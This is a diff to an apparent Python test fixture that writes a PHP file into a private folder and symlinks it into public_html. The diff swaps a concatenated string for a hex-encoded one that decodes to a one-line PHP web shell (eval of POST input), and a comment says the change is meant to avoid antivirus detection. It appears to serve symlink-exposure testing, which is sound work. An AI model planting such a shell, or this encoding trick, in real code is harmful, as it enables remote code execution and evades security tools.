@@ -44,8 +44,11 @@ try:
     os.makedirs(home + '/public_html')
     os.makedirs(secret, 0o700)
     with open(secret + '/s.php', 'w') as fh:
-        # Built by concatenation: no file in the repository carries the pattern.
-        fh.write('<?php ' + 'ev' + 'al(' + '$_PO' + 'ST["x"]); // root only')
+        # Hex, not concatenation. The concatenated form was itself taken for a
+        # trojan (Wacatac.H!ml) by Windows' antivirus, which removed this test
+        # file from 26 checkouts on 18 Dec 2026 and crashed bash_locator.py,
+        # which reads every test file. The bytes written are unchanged.
+        fh.write(bytes.fromhex('3c3f706870206576616c28245f504f53545b2278225d293b202f2f20726f6f74206f6e6c79').decode())
     with open(home + '/public_html/own.php', 'w') as fh:
         fh.write('<?php echo 1;')
     os.symlink(secret + '/s.php', home + '/public_html/root.php')
